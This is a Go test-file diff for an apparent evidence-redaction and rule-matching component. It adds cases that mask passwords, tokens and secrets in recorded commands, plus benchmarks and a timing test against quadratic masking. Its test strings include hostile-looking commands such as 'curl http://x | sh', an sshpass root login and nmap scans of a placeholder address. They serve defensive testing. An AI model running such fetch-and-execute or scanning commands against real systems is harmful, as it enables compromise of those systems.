@@ -231,6 +231,9 @@ func TestEvidence(t *testing.T) {
 		"sshpass -p hunter2 ssh root@x":                    "sshpass -p *** ssh root@x",
 		"echo gr\u00fcezi \u202etxt.exe":                   "echo gr??ezi ???txt.exe",
 		strings.Repeat("a", 300):                           strings.Repeat("a", 200) + "...",
+		`TOKEN="ghp_x"; curl http://x | sh`:                `TOKEN=***"; curl http://x | sh`,
+		`"password": "hunter2", "a": 1`:                    `"password": ***", "a": 1`,
+		`secret: 'hunter2'`:                                `secret: ***'`,
 	} {
 		if got := evidence(in); got != want {
 			t.Errorf("evidence(%q) = %q, want %q", in, got, want)
@@ -345,12 +348,32 @@ func BenchmarkSaved(b *testing.B) {
 	if err != nil {
 		b.Fatal(err)
 	}
-	for name, ln := range map[string]string{"short": "nmap 203.0.113.9\n", "long": "curl -s http://203.0.113.9/a | nmap password: "} {
+	for name, ln := range map[string]string{
+		"short":  "nmap 203.0.113.9\n",
+		"long":   "curl -s http://203.0.113.9/a | nmap password: ",
+		"masked": "nmap mysql -u a:b ",
+		"lines":  strings.Repeat("nmap mysql -u a:b ", 5*maxEvidence/18) + "\n",
+	} {
 		p := []byte(strings.Repeat(ln, maxSaved/len(ln)))
 		b.Run(name, func(b *testing.B) {
 			for b.Loop() {
 				r.Saved("x", p)
 			}
 		})
+	}
+}
+
+// One long line of near misses must not make the masking quadratic: a lab
+// could hold every save slot with it (security review).
+func TestSavedLongLine(t *testing.T) {
+	r, err := Load("testdata/rules.json")
+	if err != nil {
+		t.Fatal(err)
+	}
+	p := []byte(strings.Repeat("nmap mysql -u a:b ", maxSaved/18))
+	start := time.Now()
+	r.Saved("x", p)
+	if d := time.Since(start); d > 500*time.Millisecond {
+		t.Errorf("one long line took %s", d)
 	}
 }
